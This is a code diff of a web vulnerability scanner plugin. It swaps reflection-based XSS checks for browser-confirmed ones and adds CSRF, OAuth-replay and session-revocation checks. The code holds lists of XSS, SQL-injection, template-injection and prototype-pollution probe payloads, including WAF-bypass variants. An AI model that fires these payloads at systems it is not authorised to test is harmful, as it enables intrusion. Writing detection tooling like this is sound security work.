+        const reflParam = reflTarget.searchParams.keys().next().value;
+        if (reflParam === void 0) return done({ state });
+        const reflMarker = newMarker("xss");
+        const canary = `'"></${reflMarker}>`;
+        reflTarget.searchParams.set(reflParam, canary);
+        const reflSpec = context.target.request.toSpec();
+        reflSpec.setQuery(reflTarget.searchParams.toString());
+        const reflSent = await context.sdk.requests.send(reflSpec);
+        const reflBody = reflSent.response?.getBody()?.toText() ?? "";
+        if (!reflBody.includes(canary)) return done({ state });
+        return done({
+          findings: [{
+            name: "Reflected input without output encoding (XSS-prone)",
+            description: `The parameter \`${reflParam}\` was reflected into the response verbatim, including \`<\`, \`>\`, \`"\` and \`'\`. Browser execution is not confirmed in the Caido sandbox runtime; confirm the HTML/JS context manually.
+
+Parameter: ${reflParam}
+Canary: ${canary}`,
+            severity: Severity.MEDIUM,
+            validationStatus: "suspected",
+            correlation: { requestID: reflSent.request.getId(), locations: [] }
+          }],
           state
         });
       }
-    }
-    return continueWith({
-      nextStep: "testPollution",
-      state: {
-        ...state,
-        currentPayloadIndex: state.currentPayloadIndex + 1
-      }
-    });
-  });
-  step("testStatusOverride", async (state, context) => {
-    const spec = context.target.request.toSpec();
-    const currentQuery = context.target.request.getQuery();
-    const separator = currentQuery ? "&" : "";
-    spec.setQuery(currentQuery + separator + STATUS_PAYLOAD);
-    const { request, response } = await context.sdk.requests.send(spec);
-    if (response !== void 0 && response.getCode() === 510) {
-      return done({
-        findings: [
-          {
-            name: "Prototype Pollution \u2014 Status Code Override",
-            description: `The server is vulnerable to prototype pollution. Injecting \`${STATUS_PAYLOAD}\` caused the response status code to change to 510, indicating the server-side object prototype was polluted.
-
-**Payload used:**
-\`\`\`
-${STATUS_PAYLOAD}
-\`\`\`
-
-This confirms server-side prototype pollution with control over HTTP response properties.`,
-            severity: Severity.HIGH,
-            correlation: {
-              requestID: request.getId(),
-              locations: []
-            }
-          }
-        ],
-        state
-      });
-    }
-    return done({ state });
-  });
-  return {
-    metadata: {
-      id: "prototype-pollution",
-      name: "Prototype Pollution",
-      description: "Detects server-side JavaScript prototype pollution via query parameter injection",
-      type: "active",
-      tags: [Tags.PROTOTYPE_POLLUTION, Tags.INJECTION],
-      severities: [Severity.HIGH],
-      aggressivity: {
-        minRequests: 1,
-        maxRequests: POLLUTION_PAYLOADS.length + 1
-      }
-    },
-    dedupeKey: keyStrategy().withHost().withPort().withPath().build(),
-    initState: () => ({
-      currentPayloadIndex: 0
-    })
-  };
-});
-
-// packages/backend/src/checks/reflected-xss-advanced/index.ts
-function isHtmlResponse(response) {
-  const contentType = response.getHeader("Content-Type")?.[0]?.toLowerCase();
-  return contentType === void 0 || contentType.includes("text/html");
-}
-var PAYLOADS6 = [
-  // HTML context
-  { payload: "<img src=x onerror=alert(1)>", context: "html", description: "Image tag with onerror" },
-  { payload: "<svg/onload=alert(1)>", context: "html", description: "SVG tag with onload" },
-  { payload: "<details open ontoggle=alert(1)>", context: "html", description: "Details tag with ontoggle" },
-  { payload: '"><script>alert(1)</script>', context: "html", description: "Break attribute and inject script" },
-  { payload: "<input onfocus=alert(1) autofocus>", context: "html", description: "Input tag with autofocus" },
-  // Attribute context
-  { payload: '" onfocus=alert(1) autofocus="', context: "attribute", description: "Double-quote attribute breakout" },
-  { payload: "' onfocus=alert(1) autofocus='", context: "attribute", description: "Single-quote attribute breakout" },
-  { payload: '" onmouseover="alert(1)', context: "attribute", description: "Event handler injection via double-quote" },
-  // JavaScript context
-  { payload: "'-alert(1)-'", context: "javascript", description: "Single-quote JS string breakout" },
-  { payload: "';alert(1)//", context: "javascript", description: "Single-quote JS with statement injection" },
-  { payload: "</script><script>alert(1)</script>", context: "javascript", description: "Script tag breakout" },
-  // URL context
-  { payload: "javascript:alert(1)", context: "url", description: "javascript: URI scheme" },
-  // WAF bypass
-  { payload: "<img src=x onerror=alert&#40;1&#41;>", context: "waf-bypass", description: "HTML entity encoded parentheses" },
-  { payload: "<svg/onload=confirm(1)>", context: "waf-bypass", description: "SVG with confirm instead of alert" },
-  { payload: "<img/src=x onerror=alert(1)>", context: "waf-bypass", description: "Slash instead of space" }
-];
-var reflected_xss_advanced_default = defineCheck(({ step }) => {
-  step("findParameters", (state, context) => {
-    const testParams = extractParameters2(context);
-    if (testParams.length === 0) {
-      return done({ state });
-    }
-    return continueWith({
-      nextStep: "testPayloads",
-      state: { ...state, testParams, currentPayloadIndex: 0 }
-    });
-  });
-  step("testPayloads", async (state, context) => {
-    if (state.testParams.length === 0 || state.currentPayloadIndex >= PAYLOADS6.length) {
-      return done({ state });
-    }
-    const payloadConfig = PAYLOADS6[state.currentPayloadIndex];
-    if (payloadConfig === void 0) {
-      return done({ state });
-    }
-    const originalBody = context.target.response?.getBody()?.toText();
-    for (const param of state.testParams) {
+      const marker = newMarker("xss");
+      const target = new URL(context.target.request.getUrl());
+      const parameter = target.searchParams.keys().next().value ?? "offensia_probe";
+      const baselineUrl = target.toString();
+      const payload = `<img src=x onerror="window.__offensia_xss_proof='${marker}'">`;
+      target.searchParams.set(parameter, payload);
+      const browser = browserFactory(context.config.motor.browser);
+      const page = await browser.open(baselineUrl);
       try {
-        const requestSpec = param.inject(payloadConfig.payload);
-        const { request, response } = await context.sdk.requests.send(requestSpec);
-        if (response === void 0 || !isHtmlResponse(response)) continue;
-        const responseBody = response.getBody()?.toText();
-        if (responseBody === void 0) continue;
-        const hasReflection = responseBody.includes(payloadConfig.payload);
-        if (hasReflection) {
-          const originalCount = originalBody !== void 0 ? originalBody.split(payloadConfig.payload).length - 1 : 0;
-          const newCount = responseBody.split(payloadConfig.payload).length - 1;
-          if (newCount > originalCount) {
-            const repeat = await context.sdk.requests.send(param.inject(payloadConfig.payload));
-            if (!repeat.response?.getBody()?.toText()?.includes(payloadConfig.payload)) continue;
-            return done({
-              findings: [
-                {
-                  name: `Potential reflected XSS (${payloadConfig.context}) in parameter '${param.name}'`,
-                  description: `Parameter \`${param.name}\` in ${param.source} reflected the payload unencoded in two independent responses. This confirms reflection; browser execution and impact still require validation.
+        const baseline = await page.evaluate("window.__offensia_xss_proof");
+        if (baseline === marker) return done({ state });
+        await page.navigate(target.toString());
+        const executed = await page.evaluate("window.__offensia_xss_proof");
+        if (executed !== marker) return done({ state });
+        return done({
+          findings: [{
+            name: "Cross-Site Scripting confirmed in browser",
+            description: `The inert payload executed after navigation and set the expected marker. The baseline did not contain that marker.
 
-**Payload used:**
-\`\`\`
-${payloadConfig.payload}
-\`\`\`
+Parameter: ${parameter}
+Probe URL: ${target.toString()}`,
+            severity: Severity.HIGH,
+            validationStatus: "validated",
+            correlation: { requestID: context.target.request.getId(), locations: [] }
+          }],
+          state
+        });
+      } finally {
+        await page.close();
+        await browser.close();
+      }
+    });
+    return {
+      metadata: {
+        id: "reflected-xss-advanced",
+        name: "Reflected and DOM XSS",
+        description: "Requires execution in the isolated browser instead of reflection",
+        type: "active",
+        tags: [Tags.XSS],
+        severities: [Severity.HIGH, Severity.MEDIUM],
+        aggressivity: { minRequests: 1, maxRequests: 2 },
+        requiredCapabilities: ["browser"]
+      },
+      dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build()
+    };
+  });
+}
+var reflectedXssAdvanced = createXssCheck();
+function createStoredXssCheck(browserFactory = defaultBrowserFactory) {
+  return defineCheck(({ step }) => {
+    step("browser", async (state, context) => {
+      if (context.config.motor?.browser.enabled === false) {
+        const sa = context.config.motor?.identities.accountARequestID;
+        const sb = context.config.motor?.identities.accountBRequestID;
+        if (!sa || !sb) return done({ state });
+        const [aEntry, bEntry] = await Promise.all([context.sdk.requests.get(sa), context.sdk.requests.get(sb)]);
+        if (!aEntry || !bEntry) return done({ state });
+        const storedMarker = newMarker("stored-xss");
+        const storedCanary = `'"></${storedMarker}>`;
+        const sSpec = aEntry.request.toSpec();
+        if (aEntry.request.getMethod().toUpperCase() === "GET") {
+          const q = new URLSearchParams(aEntry.request.getQuery());
+          q.set("offensia_stored", storedCanary);
+          sSpec.setQuery(q.toString());
+        } else {
+          const q = new URLSearchParams(aEntry.request.getBody()?.toText() ?? "");
+          q.set("offensia_stored", storedCanary);
+          sSpec.setBody(q.toString(), { updateContentLength: true });
+        }
+        const beforeBody = (await context.sdk.requests.send(bEntry.request.toSpec())).response?.getBody()?.toText() ?? "";
+        if (beforeBody.includes(storedCanary)) return done({ state });
+        await context.sdk.requests.send(sSpec);
+        const afterSent = await context.sdk.requests.send(bEntry.request.toSpec());
+        const afterBody = afterSent.response?.getBody()?.toText() ?? "";
+        if (!afterBody.includes(storedCanary)) return done({ state });
+        return done({
+          findings: [{
+            name: "Stored input reflected cross-account without encoding (XSS-prone)",
+            description: `Content stored through account A was reflected verbatim in account B's view, including \`<\`, \`>\`, \`"\` and \`'\`. Browser execution is not confirmed in the Caido sandbox runtime; confirm the context manually.
 
-**Technique:** ${payloadConfig.description}`,
-                  severity: Severity.HIGH,
-                  correlation: {
-                    requestID: request.getId(),
-                    locations: []
-                  }
-                }
-              ],
-              state
-            });
+View request: ${afterSent.request.getId()}`,
+            severity: Severity.MEDIUM,
+            validationStatus: "suspected",
+            correlation: { requestID: afterSent.request.getId(), locations: [] }
+          }],
+          state
+        });
+      }
+      const accountAID = context.config.motor?.identities.accountARequestID;
+      const accountBID = context.config.motor?.identities.accountBRequestID;
+      if (!accountAID || !accountBID) return done({ state });
+      const [accountA, accountB] = await Promise.all([
+        context.sdk.requests.get(accountAID),
+        context.sdk.requests.get(accountBID)
+      ]);
+      if (!accountA || !accountB) return done({ state });
+      const marker = newMarker("stored-xss");
+      const payload = `<img src=x onerror="window.__offensia_stored_proof='${marker}'">`;
+      const storeSpec = accountA.request.toSpec();
+      if (accountA.request.getMethod().toUpperCase() === "GET") {
+        const params = new URLSearchParams(accountA.request.getQuery());
+        params.set("offensia_stored", payload);
+        storeSpec.setQuery(params.toString());
+      } else {
+        const params = new URLSearchParams(accountA.request.getBody()?.toText() ?? "");
+        params.set("offensia_stored", payload);
+        storeSpec.setBody(params.toString(), { updateContentLength: true });
+      }
+      const browser = browserFactory(context.config.motor.browser);
+      const viewUrl = accountB.request.getUrl();
+      const page = await browser.open("about:blank");
+      try {
+        const cookies = accountB.request.getHeader("Cookie") ?? [];
+        for (const header of cookies) {
+          for (const pair of header.split(";")) {
+            const separator = pair.indexOf("=");
+            if (separator <= 0) continue;
+            await page.setCookie(pair.slice(0, separator).trim(), pair.slice(separator + 1).trim(), viewUrl);
           }
         }
-      } catch {
-        continue;
+        await page.navigate(viewUrl);
+        const baseline = await page.evaluate("window.__offensia_stored_proof");
+        if (baseline === marker) return done({ state });
+        const { request: storeRequest } = await context.sdk.requests.send(storeSpec);
+        await page.navigate(viewUrl);
+        const executed = await page.evaluate("window.__offensia_stored_proof");
+        if (executed !== marker) return done({ state });
+        return done({
+          findings: [{
+            name: "Stored XSS confirmed through second account",
+            description: `Content stored through the first test account executed in the second account's browser view. The second account had no such marker before storage.
+
+View URL: ${viewUrl}`,
+            severity: Severity.HIGH,
+            validationStatus: "validated",
+            correlation: { requestID: storeRequest.getId(), locations: [] }
+          }],
+          state
+        });
+      } finally {
+        await page.close();
+        await browser.close();
       }
-    }
-    return continueWith({
-      nextStep: "testPayloads",
-      state: { ...state, currentPayloadIndex: state.currentPayloadIndex + 1 }
+    });
+    return {
+      metadata: {
+        id: "stored-xss-detection",
+        name: "Stored XSS Detection",
+        description: "Confirms stored XSS through a second test account",
+        type: "active",
+        tags: [Tags.XSS],
+        severities: [Severity.HIGH, Severity.MEDIUM],
+        aggressivity: { minRequests: 1, maxRequests: 2 },
+        requiredCapabilities: ["browser", "identity"]
+      },
+      dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build()
+    };
+  });
+}
+var storedXssDetection = createStoredXssCheck();
+function createCsrfCheck(browserFactory = defaultBrowserFactory) {
+  return defineCheck(({ step }) => {
+    step("browser", async (state, context) => {
+      if (context.config.motor?.browser.enabled === false) {
+        const method = context.target.request.getMethod().toUpperCase();
+        if (!["POST", "PUT", "DELETE", "PATCH"].includes(method)) return done({ state });
+        const req = context.target.request;
+        const usesCookieAuth = (req.getHeader("Cookie") ?? []).length > 0;
+        if (!usesCookieAuth) return done({ state });
+        const bodyText = req.getBody()?.toText() ?? "";
+        const query = req.getQuery();
+        const hasToken = /csrf|xsrf|authenticity_token|__requestverificationtoken|anti-?csrf/i.test(`${bodyText}
+${query}`) || (req.getHeader("X-CSRF-Token") ?? []).length > 0 || (req.getHeader("X-XSRF-Token") ?? []).length > 0 || (req.getHeader("Anti-CSRF-Token") ?? []).length > 0;
+        if (hasToken) return done({ state });
+        const probe = context.target.response ?? (await context.sdk.requests.send(req.toSpec())).response;
+        const setCookies = probe?.getHeader("Set-Cookie") ?? [];
+        const sameSiteProtected = setCookies.some((cookie) => /samesite=(lax|strict)/i.test(cookie));
+        if (sameSiteProtected) return done({ state });
+        return done({
+          findings: [{
+            name: "State-changing request without anti-CSRF token",
+            description: `A ${method} request authenticates with cookies, carries no anti-CSRF token, and no SameSite=Lax/Strict protection was observed on the session cookie. Cross-origin exploitation was not confirmed in the Caido sandbox runtime; verify manually.
+
+Target: ${req.getUrl()}`,
+            severity: Severity.MEDIUM,
+            validationStatus: "suspected",
+            correlation: { requestID: req.getId(), locations: [] }
+          }],
+          state
+        });
+      }
+      const readID = context.config.motor?.identities.syntheticObjectRequestIDs[0];
+      if (!readID) return done({ state });
+      const readEntry = await context.sdk.requests.get(readID);
+      if (!readEntry || readEntry.request.getMethod().toUpperCase() !== "GET") return done({ state });
+      const baseline = await context.sdk.requests.send(readEntry.request.toSpec());
+      const baselineBody = baseline.response?.getBody()?.toText() ?? "";
+      const marker = newMarker("csrf");
+      if (baselineBody.includes(marker)) return done({ state });
+      const body = new URLSearchParams(context.target.request.getBody()?.toText() ?? "");
+      body.set("offensia_csrf", marker);
+      const targetUrl = context.target.request.getUrl();
+      const browser = browserFactory(context.config.motor.browser);
+      const page = await browser.open("about:blank");
+      try {
+        const result4 = await page.evaluate(`(async () => {
+          try {
+            await fetch(${JSON.stringify(targetUrl)}, {
+              method: "POST",
+              mode: "no-cors",
+              credentials: "include",
+              headers: { "Content-Type": "application/x-www-form-urlencoded" },
+              body: ${JSON.stringify(body.toString())}
+            });
+            return { sent: true };
+          } catch (error) {
+            return { sent: false, error: String(error) };
+          }
+        })()`);
+        if (!result4?.sent) return done({ state });
+        const after = await context.sdk.requests.send(readEntry.request.toSpec());
+        const afterBody = after.response?.getBody()?.toText() ?? "";
+        if (!afterBody.includes(marker) || baselineBody.includes(marker)) return done({ state });
+        return done({
+          findings: [{
+            name: "CSRF state change confirmed",
+            description: `A cross-origin request created the synthetic marker ${marker}; an independent read returned that marker. The baseline read did not contain it.
+
+Target: ${targetUrl}
+Read request: ${after.request.getId()}`,
+            severity: Severity.HIGH,
+            validationStatus: "validated",
+            correlation: { requestID: after.request.getId(), locations: [] }
+          }],
+          state
+        });
+      } finally {
+        await page.close();
+        await browser.close();
+      }
+    });
+    return {
+      metadata: {
+        id: "csrf-missing",
+        name: "Cross-Site Request Forgery",
+        description: "Requires an actual state change on a synthetic object",
+        type: "active",
+        tags: [Tags.CSRF],
+        severities: [Severity.HIGH, Severity.MEDIUM],
+        aggressivity: { minRequests: 1, maxRequests: 2 },
+        requiredCapabilities: ["browser", "identity"]
+      },
+      dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build()
+    };
+  });
+}
+var csrfMissing = createCsrfCheck();
+var oauthOidc = defineCheck(({ step }) => {
+  step("replay", async (state, context) => {
+    const spec = context.target.request.toSpec();
+    const first = await context.sdk.requests.send(spec);
+    const firstBody = first.response?.getBody()?.toText() ?? "";
+    if (!firstBody.includes('"access_token"')) return done({ state });
+    const second = await context.sdk.requests.send(spec);
+    const secondBody = second.response?.getBody()?.toText() ?? "";
+    if (!secondBody.includes('"access_token"')) return done({ state });
+    return done({
+      findings: [{
+        name: "OAuth authorization code replay accepted",
+        description: `Replaying the same authorization response produced an access token twice. This demonstrates replay acceptance, not a redirect, nonce or PKCE finding.
+
+First request: ${first.request.getId()}
+Replay request: ${second.request.getId()}`,
+        severity: Severity.CRITICAL,
+        validationStatus: "validated",
+        correlation: { requestID: second.request.getId(), locations: [] }
+      }],
+      state
     });
   });
   return {
-    runOnDiscoveredTarget: true,
     metadata: {
-      id: "reflected-xss-advanced",
-      name: "Advanced Reflected Cross-Site Scripting",
-      description: "Tests all request parameters for reproducible unencoded XSS payload reflection; browser execution remains unverified",
+      id: "oauth-oidc",
+      name: "OAuth/OIDC/SAML Flow Security",
+      description: "Checks authorization-code replay with an independent repeated request",
       type: "active",
-      tags: [Tags.XSS],
-      severities: [Severity.HIGH],
-      aggressivity: {
-        minRequests: 0,
-        maxRequests: "Infinity"
-      }
+      tags: [Tags.AUTH],
+      severities: [Severity.CRITICAL],
+      aggressivity: { minRequests: 2, maxRequests: 2 },
+      requiredCapabilities: ["identity"]
     },
-    dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().withQueryKeys().build(),
-    initState: () => ({
-      testParams: [],
-      currentPayloadIndex: 0
-    }),
-    when: (target) => {
-      const { request, response } = target;
-      if (response === void 0) return false;
-      if (!isHtmlResponse(response)) return false;
-      const method = request.getMethod().toUpperCase();
-      if (!["GET", "POST"].includes(method)) return false;
-      const body = response.getBody()?.toText();
-      return body !== void 0 && body.length > 0;
-    }
+    dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build()
+  };
+});
+var sessionLifecycle = defineCheck(({ step }) => {
+  step("replay", async (state, context) => {
+    const accountID = context.config.motor?.identities.accountARequestID;
+    if (!accountID) return done({ state });
+    const account = await context.sdk.requests.get(accountID);
+    if (!account) return done({ state });
+    const authenticated = /["']?authenticated["']?\s*:\s*true/i;
+    const baseline = await context.sdk.requests.send(account.request.toSpec());
+    if (!authenticated.test(baseline.response?.getBody()?.toText() ?? "")) return done({ state });
+    await context.sdk.requests.send(context.target.request.toSpec());
+    const replay = await context.sdk.requests.send(account.request.toSpec());
+    if (!authenticated.test(replay.response?.getBody()?.toText() ?? "")) return done({ state });
+    return done({
+      findings: [{
+        name: "Session non-revocation after logout",
+        description: `The protected request remained authenticated after the logout request. This is non-revocation, not an expired-token finding.
+
+Baseline: ${baseline.request.getId()}
+Replay: ${replay.request.getId()}`,
+        severity: Severity.HIGH,
+        validationStatus: "validated",
+        correlation: { requestID: replay.request.getId(), locations: [] }
+      }],
+      state
+    });
+  });
+  return {
+    metadata: {
+      id: "session-lifecycle",
+      name: "Session Lifecycle and Revocation",
+      description: "Replays a protected identity-backed request after logout",
+      type: "active",
+      tags: [Tags.SESSION, Tags.AUTH],
+      severities: [Severity.HIGH],
+      aggressivity: { minRequests: 3, maxRequests: 3 },
+      requiredCapabilities: ["identity"]
+    },
+    dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build()
   };
 });
 
@@ -9198,8 +8109,8 @@ var server_version_disclosure_default = defineCheck(({ step }) => {
 });
 
 // packages/backend/src/checks/sqli-mssql-error/index.ts
-var PAYLOADS7 = ["'", '"', "; WAITFOR DELAY '0:0:0'--"];
-var SIGNATURES2 = [
+var PAYLOADS2 = ["'", '"', "; WAITFOR DELAY '0:0:0'--"];
+var SIGNATURES = [
   "Unclosed quotation mark",
   "Microsoft OLE DB Provider for SQL Server",
   "Incorrect syntax near",
@@ -9234,7 +8145,7 @@ var sqli_mssql_error_default = defineCheck(({ step }) => {
     if (currentParam === void 0) {
       return done({ state });
     }
-    if (state.currentPayloadIndex >= PAYLOADS7.length) {
+    if (state.currentPayloadIndex >= PAYLOADS2.length) {
       const nextParamIndex = state.currentParamIndex + 1;
       if (nextParamIndex >= state.testParams.length) {
         return done({ state });
@@ -9248,7 +8159,7 @@ var sqli_mssql_error_default = defineCheck(({ step }) => {
         }
       });
     }
-    const currentPayload = PAYLOADS7[state.currentPayloadIndex];
+    const currentPayload = PAYLOADS2[state.currentPayloadIndex];
     if (currentPayload === void 0) {
       return done({ state });
     }
@@ -9258,7 +8169,7 @@ var sqli_mssql_error_default = defineCheck(({ step }) => {
     if (testResponse !== void 0) {
       const responseBody = testResponse.getBody()?.toText();
       if (responseBody !== void 0) {
-        for (const signature of SIGNATURES2) {
+        for (const signature of SIGNATURES) {
           if (responseBody.includes(signature)) {
             return done({
               findings: [
@@ -9330,7 +8241,7 @@ ${testValue}
       severities: [Severity.CRITICAL],
       aggressivity: {
         minRequests: 1,
-        maxRequests: PAYLOADS7.length
+        maxRequests: PAYLOADS2.length
       }
     },
     dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build(),
@@ -9346,8 +8257,8 @@ ${testValue}
 });
 
 // packages/backend/src/checks/sqli-oracle-error/index.ts
-var PAYLOADS8 = ["'", '"', "' OR 1=1--"];
-var SIGNATURES3 = [
+var PAYLOADS3 = ["'", '"', "' OR 1=1--"];
+var SIGNATURES2 = [
   "ORA-00933",
   "ORA-01756",
   "ORA-06512",
@@ -9382,7 +8293,7 @@ var sqli_oracle_error_default = defineCheck(({ step }) => {
     if (currentParam === void 0) {
       return done({ state });
     }
-    if (state.currentPayloadIndex >= PAYLOADS8.length) {
+    if (state.currentPayloadIndex >= PAYLOADS3.length) {
       const nextParamIndex = state.currentParamIndex + 1;
       if (nextParamIndex >= state.testParams.length) {
         return done({ state });
@@ -9396,7 +8307,7 @@ var sqli_oracle_error_default = defineCheck(({ step }) => {
         }
       });
     }
-    const currentPayload = PAYLOADS8[state.currentPayloadIndex];
+    const currentPayload = PAYLOADS3[state.currentPayloadIndex];
     if (currentPayload === void 0) {
       return done({ state });
     }
@@ -9406,7 +8317,7 @@ var sqli_oracle_error_default = defineCheck(({ step }) => {
     if (testResponse !== void 0) {
       const responseBody = testResponse.getBody()?.toText();
       if (responseBody !== void 0) {
-        for (const signature of SIGNATURES3) {
+        for (const signature of SIGNATURES2) {
           if (responseBody.includes(signature)) {
             return done({
               findings: [
@@ -9478,7 +8389,7 @@ ${testValue}
       severities: [Severity.CRITICAL],
       aggressivity: {
         minRequests: 1,
-        maxRequests: PAYLOADS8.length
+        maxRequests: PAYLOADS3.length
       }
     },
     dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build(),
@@ -9494,8 +8405,8 @@ ${testValue}
 });
 
 // packages/backend/src/checks/sqli-postgres-error/index.ts
-var PAYLOADS9 = ["'", '"', "\\", "' OR 1=1--"];
-var SIGNATURES4 = [
+var PAYLOADS4 = ["'", '"', "\\", "' OR 1=1--"];
+var SIGNATURES3 = [
   "ERROR:  syntax error at or near",
   "unterminated quoted string",
   "pg_query()",
@@ -9529,7 +8440,7 @@ var sqli_postgres_error_default = defineCheck(({ step }) => {
     if (currentParam === void 0) {
       return done({ state });
     }
-    if (state.currentPayloadIndex >= PAYLOADS9.length) {
+    if (state.currentPayloadIndex >= PAYLOADS4.length) {
       const nextParamIndex = state.currentParamIndex + 1;
       if (nextParamIndex >= state.testParams.length) {
         return done({ state });
@@ -9543,7 +8454,7 @@ var sqli_postgres_error_default = defineCheck(({ step }) => {
         }
       });
     }
-    const currentPayload = PAYLOADS9[state.currentPayloadIndex];
+    const currentPayload = PAYLOADS4[state.currentPayloadIndex];
     if (currentPayload === void 0) {
       return done({ state });
     }
@@ -9553,7 +8464,7 @@ var sqli_postgres_error_default = defineCheck(({ step }) => {
     if (testResponse !== void 0) {
       const responseBody = testResponse.getBody()?.toText();
       if (responseBody !== void 0) {
-        for (const signature of SIGNATURES4) {
+        for (const signature of SIGNATURES3) {
           if (responseBody.includes(signature)) {
             return done({
               findings: [
@@ -9602,7 +8513,7 @@ ${signature}
       severities: [Severity.CRITICAL],
       aggressivity: {
         minRequests: 1,
-        maxRequests: PAYLOADS9.length
+        maxRequests: PAYLOADS4.length
       }
     },
     dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build(),
@@ -9618,8 +8529,8 @@ ${signature}
 });
 
 // packages/backend/src/checks/sqli-sqlite-error/index.ts
-var PAYLOADS10 = ["'", '"', "' OR 1=1--"];
-var SIGNATURES5 = [
+var PAYLOADS5 = ["'", '"', "' OR 1=1--"];
+var SIGNATURES4 = [
   "SQLITE_ERROR",
   "SQLite3::",
   "sqlite3.OperationalError",
@@ -9653,7 +8564,7 @@ var sqli_sqlite_error_default = defineCheck(({ step }) => {
     if (currentParam === void 0) {
       return done({ state });
     }
-    if (state.currentPayloadIndex >= PAYLOADS10.length) {
+    if (state.currentPayloadIndex >= PAYLOADS5.length) {
       const nextParamIndex = state.currentParamIndex + 1;
       if (nextParamIndex >= state.testParams.length) {
         return done({ state });
@@ -9667,7 +8578,7 @@ var sqli_sqlite_error_default = defineCheck(({ step }) => {
         }
       });
     }
-    const currentPayload = PAYLOADS10[state.currentPayloadIndex];
+    const currentPayload = PAYLOADS5[state.currentPayloadIndex];
     if (currentPayload === void 0) {
       return done({ state });
     }
@@ -9677,7 +8588,7 @@ var sqli_sqlite_error_default = defineCheck(({ step }) => {
     if (testResponse !== void 0) {
       const responseBody = testResponse.getBody()?.toText();
       if (responseBody !== void 0) {
-        for (const signature of SIGNATURES5) {
+        for (const signature of SIGNATURES4) {
           if (responseBody.includes(signature)) {
             return done({
               findings: [
@@ -9749,7 +8660,7 @@ ${testValue}
       severities: [Severity.CRITICAL],
       aggressivity: {
         minRequests: 1,
-        maxRequests: PAYLOADS10.length
+        maxRequests: PAYLOADS5.length
       }
     },
     dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build(),
@@ -9760,258 +8671,6 @@ ${testValue}
     }),
     when: (target) => {
       return hasParameters(target);
-    }
-  };
-});
-
-// packages/backend/src/checks/ssti-advanced/index.ts
-var MARKER = "__ssti_adv__";
-var FIRST_EXPRESSION = "1337*7331";
-var SECOND_EXPRESSION = "1723*1487";
-var FIRST_RESULT = String(1337 * 7331);
-var SECOND_RESULT = String(1723 * 1487);
-var MATH_PAYLOADS = [
-  { payload: "{{1337*7331}}", expected: FIRST_RESULT, engine: "Jinja2/Twig/Nunjucks" },
-  { payload: "${1337*7331}", expected: FIRST_RESULT, engine: "Freemarker/Mako/EL" },
-  { payload: "<%= 1337*7331 %>", expected: FIRST_RESULT, engine: "ERB/EJS" },
-  { payload: "{1337*7331}", expected: FIRST_RESULT, engine: "Smarty" },
-  { payload: "[[${1337*7331}]]", expected: FIRST_RESULT, engine: "Thymeleaf" },
-  { payload: "#{1337*7331}", expected: FIRST_RESULT, engine: "Pug/Jade/EL" },
-  { payload: "{{= 1337*7331 }}", expected: FIRST_RESULT, engine: "doT.js" },
-  { payload: "${{1337*7331}}", expected: FIRST_RESULT, engine: "Spring EL" }
-];
-var ERROR_PAYLOADS2 = [
-  { payload: "{{7*'7'}}", engine: "Jinja2/Twig" },
-  { payload: "${7*'7'}", engine: "Freemarker/EL" },
-  { payload: "<%= 7*'7' %>", engine: "ERB" },
-  { payload: "{{undefined_var_xyz}}", engine: "Jinja2/Twig/Nunjucks" },
-  { payload: "${undefined_var_xyz}", engine: "Freemarker/EL" },
-  { payload: "{{7*}}", engine: "Jinja2/Twig" },
-  { payload: "#{undefined_var_xyz}", engine: "Pug/Jade" },
-  { payload: "{{#with 'invalid'}}", engine: "Handlebars" }
-];
-var TEMPLATE_ERROR_SIGNATURES = [
-  "jinja2.exceptions.TemplateSyntaxError",
-  "jinja2.exceptions.UndefinedError",
-  "TemplateSyntaxError",
-  "UndefinedError",
-  "Twig_Error_Syntax",
-  "Twig_Error_Runtime",
-  "twig error",
-  "Unexpected character",
-  "Unknown filter",
-  "freemarker.template.TemplateException",
-  "freemarker.core.InvalidReferenceException",
-  "FreeMarker template error",
-  "Smarty_Compiler_Exception",
-  "Smarty: Syntax error",
-  "Smarty error",
-  "ActionView::Template::Error",
-  "ERB::Util",
-  "erb template",
-  "template syntax error",
-  "template compilation error",
-  "template parse error",
-  "Velocity",
-  "VelocityException",
-  "mako.exceptions",
-  "MakoException",
-  "jade.exceptions",
-  "pug error",
-  "PugException",
-  "Handlebars.Exception",
-  "handlebars error",
-  "nunjucks.TemplateError",
-  "nunjucks error",
-  "ELException",
-  "javax.el.ELException",
-  "PropertyNotFoundException"
-];
-function getMathPayloads(aggressivity) {
-  switch (aggressivity) {
-    case ScanAggressivity.LOW:
-      return MATH_PAYLOADS.slice(0, 3);
-    case ScanAggressivity.MEDIUM:
-      return MATH_PAYLOADS.slice(0, 6);
-    case ScanAggressivity.HIGH:
-      return MATH_PAYLOADS;
-    default:
-      return MATH_PAYLOADS.slice(0, 3);
-  }
-}
-function getErrorPayloads(aggressivity) {
-  switch (aggressivity) {
-    case ScanAggressivity.LOW:
-      return ERROR_PAYLOADS2.slice(0, 2);
-    case ScanAggressivity.MEDIUM:
-      return ERROR_PAYLOADS2.slice(0, 5);
-    case ScanAggressivity.HIGH:
-      return ERROR_PAYLOADS2;
-    default:
-      return ERROR_PAYLOADS2.slice(0, 2);
-  }
-}
-var ssti_advanced_default = defineCheck(({ step }) => {
-  step("findReflectedParameters", (state, context) => {
-    const testParams = extractReflectedParameters(context);
-    if (testParams.length === 0) {
-      return done({ state });
-    }
-    return continueWith({
-      nextStep: "testMathPayloads",
-      state: { ...state, testParams, currentParamIndex: 0, currentPayloadIndex: 0, phase: "math" }
-    });
-  });
-  step("testMathPayloads", async (state, context) => {
-    const payloads = getMathPayloads(context.config.aggressivity);
-    if (state.currentParamIndex >= state.testParams.length || state.currentPayloadIndex >= payloads.length) {
-      return continueWith({
-        nextStep: "testErrorPayloads",
-        state: { ...state, currentParamIndex: 0, currentPayloadIndex: 0, phase: "error" }
-      });
-    }
-    const currentParam = state.testParams[state.currentParamIndex];
-    const currentPayload = payloads[state.currentPayloadIndex];
-    if (currentParam === void 0 || currentPayload === void 0) {
-      return done({ state });
-    }
-    try {
